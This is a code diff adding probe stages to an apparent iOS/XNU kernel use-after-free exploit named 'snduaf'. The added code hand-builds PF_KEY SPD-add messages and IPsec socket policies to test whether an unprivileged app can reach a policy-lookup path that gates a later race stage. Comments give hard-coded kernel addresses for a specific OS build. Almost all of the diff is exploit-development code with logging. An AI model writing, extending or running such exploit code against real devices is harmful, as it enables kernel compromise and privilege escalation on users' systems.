@@ -118,9 +118,45 @@
 #define SND_IPSEC_DIR_OUTBOUND      2
 #define SND_IPSEC_MODE_TRANSPORT    1
 #define SND_IPSEC_LEVEL_USE         1
+#define SND_IPSEC_LEVEL_REQUIRE     2
 #define SND_IPSEC_KIND_ENTRUST      0
 #define SND_IPSEC_KIND_IPSEC        1
 #define SND_IPSEC_KIND_BYPASS       2
+#define SND_IPSEC_KIND_IPSEC_REQ    3
+/* PF_KEY experiment: ip_output_list only calls ipsec4_getpolicybysock(so)
+ * when ipsec_nonoffload_policy_count > 0 (27.0.1 0xa55eb20, counter
+ * 0xfffffff00ad1c798, incremented in key_spdadd). Socket IP_IPSEC_POLICY alone
+ * does not bump it. Test whether PF_KEY is reachable unprivileged and try to
+ * add a harmless OUTBOUND NONE SPD policy for 203.0.113.1/32. */
+#ifndef PF_KEY
+#define PF_KEY 30
+#endif
+#ifndef PF_KEY_V2
+#define PF_KEY_V2 2
+#endif
+#define SND_SADB_X_SPDADD        14
+#define SND_SADB_EXT_ADDRESS_SRC 5
+#define SND_SADB_EXT_ADDRESS_DST 6
+#define SND_IPSEC_POLICY_NONE    1
+struct snd_sadb_msg {
+    uint8_t  sadb_msg_version;
+    uint8_t  sadb_msg_type;
+    uint8_t  sadb_msg_errno;
+    uint8_t  sadb_msg_satype;
+    uint16_t sadb_msg_len;
+    uint16_t sadb_msg_reserved;
+    uint32_t sadb_msg_seq;
+    uint32_t sadb_msg_pid;
+};
+struct snd_sadb_address {
+    uint16_t sadb_address_len;
+    uint16_t sadb_address_exttype;
+    uint8_t  sadb_address_proto;
+    uint8_t  sadb_address_prefixlen;
+    uint16_t sadb_address_reserved;
+};
+_Static_assert(sizeof(struct snd_sadb_msg) == 16, "sadb_msg size");
+_Static_assert(sizeof(struct snd_sadb_address) == 8, "sadb_address size");
 struct snd_sadb_x_policy {
     uint16_t sadb_x_policy_len;
     uint16_t sadb_x_policy_exttype;
@@ -473,6 +509,7 @@ static const char *snd_ipsec_kind_name(int kind) {
         case SND_IPSEC_KIND_ENTRUST: return "entrust";
         case SND_IPSEC_KIND_IPSEC:   return "ipsec-esp-use";
         case SND_IPSEC_KIND_BYPASS:  return "bypass";
+        case SND_IPSEC_KIND_IPSEC_REQ: return "ipsec-esp-require";
         default: return "?";
     }
 }
@@ -487,7 +524,7 @@ static size_t snd_build_secpolicy(uint8_t *buf, size_t cap, int kind) {
     struct snd_sadb_x_policy *p = (struct snd_sadb_x_policy *)(void *)buf;
     p->sadb_x_policy_exttype = SND_SADB_X_EXT_POLICY;
     p->sadb_x_policy_dir = SND_IPSEC_DIR_OUTBOUND;
-    if (kind == SND_IPSEC_KIND_IPSEC) {
+    if (kind == SND_IPSEC_KIND_IPSEC || kind == SND_IPSEC_KIND_IPSEC_REQ) {
         p->sadb_x_policy_len = 3;
         p->sadb_x_policy_type = SND_IPSEC_POLICY_IPSEC;
         struct snd_sadb_x_ipsecrequest *r =
@@ -495,7 +532,8 @@ static size_t snd_build_secpolicy(uint8_t *buf, size_t cap, int kind) {
         r->sadb_x_ipsecrequest_len = (uint16_t)sizeof(*r);
         r->sadb_x_ipsecrequest_proto = IPPROTO_ESP;
         r->sadb_x_ipsecrequest_mode = SND_IPSEC_MODE_TRANSPORT;
-        r->sadb_x_ipsecrequest_level = SND_IPSEC_LEVEL_USE;
+        r->sadb_x_ipsecrequest_level = (kind == SND_IPSEC_KIND_IPSEC_REQ)
+                                       ? SND_IPSEC_LEVEL_REQUIRE : SND_IPSEC_LEVEL_USE;
         r->sadb_x_ipsecrequest_reqid = 0;
         return 24;
     }
@@ -513,6 +551,135 @@ static int snd_set_ipsec_policy(int u, int kind, int *out_err) {
     int e = (r == 0) ? 0 : errno;
     if (out_err) *out_err = e;
     return r;
+}
+
+// Stage P3: IP_IPSEC_POLICY type IPSEC + level REQUIRE with no SA. If
+// ip_output_list actually consults the socket policy (ipsec_nonoffload_policy_count
+// > 0), the packet is dropped and sendto() fails; if the lookup is skipped the
+// sendto returns 8. Returns sendto() result (8 = policy path inactive, <0 = active).
+static int snd_ipsec_require_test(struct sockaddr_in *dst, const char *tag) {
+    int u = socket(AF_INET, SOCK_DGRAM, 0);
+    if (u < 0) {
+        [[ProbeLog shared] log:@"snduaf: %s socket fail errno=%d", tag, errno];
+        return 0;
+    }
+    int pe = 0;
+    int pr = snd_set_ipsec_policy(u, SND_IPSEC_KIND_IPSEC_REQ, &pe);
+    [[ProbeLog shared] log:@"snduaf: %s setsockopt(IP_IPSEC_POLICY ipsec-esp-require) ret=%d errno=%d(%s)",
+        tag, pr, pe, strerror(pe)];
+    int sret = 0;
+    if (pr == 0) {
+        uint8_t b[8];
+        memset(b, 0x51, sizeof b);
+        errno = 0;
+        ssize_t sr = sendto(u, b, sizeof b, 0, (struct sockaddr *)dst, sizeof *dst);
+        int se = errno;
+        sret = (int)sr;
+        int soerr = -1;
+        socklen_t sl = sizeof soerr;
+        (void)getsockopt(u, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+        [[ProbeLog shared] log:@"snduaf: %s sendto(8) -> %zd errno=%d(%s) soerr=%d",
+            tag, sr, se, strerror(se), soerr];
+    }
+    close(u);
+    return sret;
+}
+
+// Stage K: is PF_KEY reachable and can we add a harmless OUTBOUND SPD policy
+// (IPSEC_POLICY_NONE, dst 203.0.113.1/32) via SADB_X_SPDADD?
+// Returns 1 if the kernel replied with errno == 0.
+static int snd_pfkey_spdadd_test(struct sockaddr_in *dst) {
+    (void)dst;
+    uint8_t buf[96];
+    memset(buf, 0, sizeof buf);
+    struct snd_sadb_msg *msg = (struct snd_sadb_msg *)(void *)buf;
+    msg->sadb_msg_version = PF_KEY_V2;
+    msg->sadb_msg_type = SND_SADB_X_SPDADD;
+    msg->sadb_msg_satype = 0;
+    msg->sadb_msg_len = 10; /* 80 bytes / 8 */
+    msg->sadb_msg_seq = 1;
+    msg->sadb_msg_pid = 0;
+
+    struct snd_sadb_address *sa = (struct snd_sadb_address *)(void *)(buf + 16);
+    sa->sadb_address_len = 3; /* 24 bytes / 8 */
+    sa->sadb_address_exttype = SND_SADB_EXT_ADDRESS_SRC;
+    sa->sadb_address_proto = 0;
+    sa->sadb_address_prefixlen = 0;
+    struct sockaddr_in *sin = (struct sockaddr_in *)(void *)(buf + 24);
+    sin->sin_len = sizeof *sin;
+    sin->sin_family = AF_INET;
+    sin->sin_port = 0;
+    sin->sin_addr.s_addr = htonl(INADDR_ANY);
+
+    struct snd_sadb_address *da = (struct snd_sadb_address *)(void *)(buf + 40);
+    da->sadb_address_len = 3;
+    da->sadb_address_exttype = SND_SADB_EXT_ADDRESS_DST;
+    da->sadb_address_proto = 0;
+    da->sadb_address_prefixlen = 32;
+    struct sockaddr_in *din = (struct sockaddr_in *)(void *)(buf + 48);
+    din->sin_len = sizeof *din;
+    din->sin_family = AF_INET;
+    din->sin_port = 0;
+    din->sin_addr.s_addr = inet_addr(SND_TEST_DEST);
+
+    struct snd_sadb_x_policy *pol = (struct snd_sadb_x_policy *)(void *)(buf + 64);
+    pol->sadb_x_policy_len = 2; /* 16 bytes / 8 */
+    pol->sadb_x_policy_exttype = SND_SADB_X_EXT_POLICY;
+    pol->sadb_x_policy_type = SND_IPSEC_POLICY_NONE;
+    pol->sadb_x_policy_dir = SND_IPSEC_DIR_OUTBOUND;
+
+    errno = 0;
+    int fd = socket(PF_KEY, SOCK_RAW, PF_KEY_V2);
+    int fe = errno;
+    [[ProbeLog shared] log:@"snduaf: K socket(PF_KEY, SOCK_RAW, PF_KEY_V2) -> fd=%d errno=%d(%s)",
+        fd, fe, strerror(fe)];
+    if (fd < 0) return 0;
+
+    errno = 0;
+    ssize_t sr = send(fd, buf, 80, 0);
+    int se = errno;
+    if (sr < 0) {
+        struct sockaddr ks;
+        memset(&ks, 0, sizeof ks);
+        ks.sa_len = sizeof ks;
+        ks.sa_family = PF_KEY;
+        errno = 0;
+        sr = sendto(fd, buf, 80, 0, &ks, sizeof ks);
+        se = errno;
+        [[ProbeLog shared] log:@"snduaf: K sendto(PF_KEY SPDADD NONE 80) -> %zd errno=%d(%s)", sr, se, strerror(se)];
+    } else {
+        [[ProbeLog shared] log:@"snduaf: K send(PF_KEY SPDADD NONE 80) -> %zd errno=%d(%s)", sr, se, strerror(se)];
+    }
+
+    int ok = 0;
+    if (sr >= 0) {
+        struct pollfd pfd;
+        pfd.fd = fd;
+        pfd.events = POLLIN;
+        pfd.revents = 0;
+        int pr = poll(&pfd, 1, 200);
+        if (pr > 0 && (pfd.revents & POLLIN)) {
+            uint8_t rbuf[512];
+            errno = 0;
+            ssize_t rr = recv(fd, rbuf, sizeof rbuf, 0);
+            int re = errno;
+            unsigned rtype = 0, rerr = 0, rlen = 0, rver = 0;
+            if (rr >= 16) {
+                struct snd_sadb_msg *rm = (struct snd_sadb_msg *)(void *)rbuf;
+                rver = rm->sadb_msg_version;
+                rtype = rm->sadb_msg_type;
+                rerr = rm->sadb_msg_errno;
+                rlen = rm->sadb_msg_len;
+            }
+            [[ProbeLog shared] log:@"snduaf: K PF_KEY reply n=%zd errno=%d(%s) version=%u type=%u errno_field=%u len=%u",
+                rr, re, strerror(re), rver, rtype, rerr, rlen];
+            if (rr >= 16 && rtype == SND_SADB_X_SPDADD && rerr == 0) ok = 1;
+        } else {
+            [[ProbeLog shared] log:@"snduaf: K PF_KEY no reply within 200ms poll=%d revents=%#x", pr, pfd.revents];
+        }
+    }
+    close(fd);
+    return ok;
 }
 
 // Stage P: can an unprivileged app install IP_IPSEC_POLICY (so inp_sp != NULL)?
@@ -810,6 +977,23 @@ void ProbeSndUAF(void) {
 
     // Stage P: unprivileged IP_IPSEC_POLICY reachability (inp->inp_sp != NULL)
     int ipsec_mask = snd_ipsec_policy_probe(&dst);
+
+    // Stage P3 / K: is the socket-policy lookup path actually active
+    // (ipsec_nonoffload_policy_count > 0)? Can PF_KEY add an SPD policy?
+    int req_pre = snd_ipsec_require_test(&dst, "P3-pre");
+    int spd_ok = snd_pfkey_spdadd_test(&dst);
+    int req_post = snd_ipsec_require_test(&dst, "P3-post");
+    int ipsec_path_active = (req_pre < 0) || (req_post < 0);
+    [[ProbeLog shared] log:@"snduaf: P3 req_pre=%d spd_ok=%d req_post=%d ipsec_path_active=%d (sendto<0 => socket policy consulted)",
+        req_pre, spd_ok, req_post, ipsec_path_active];
+    snd_write_last([NSString stringWithFormat:@"snduaf: P3 req_pre=%d spd_ok=%d req_post=%d active=%d",
+        req_pre, spd_ok, req_post, ipsec_path_active]);
+    if (!ipsec_path_active) {
+        [[ProbeLog shared] log:@"snduaf: ipsec socket-policy lookup inactive (ipsec_nonoffload_policy_count==0); skip Stage E race"];
+        snd_write_last(@"snduaf: skip Stage E (ipsec lookup inactive)");
+        close(kfd);
+        return;
+    }
 
     // Stage A: isolate which socket options break flow_divert_disable
     snd_plain_variant(&dst, "ctl0", 0, 0);
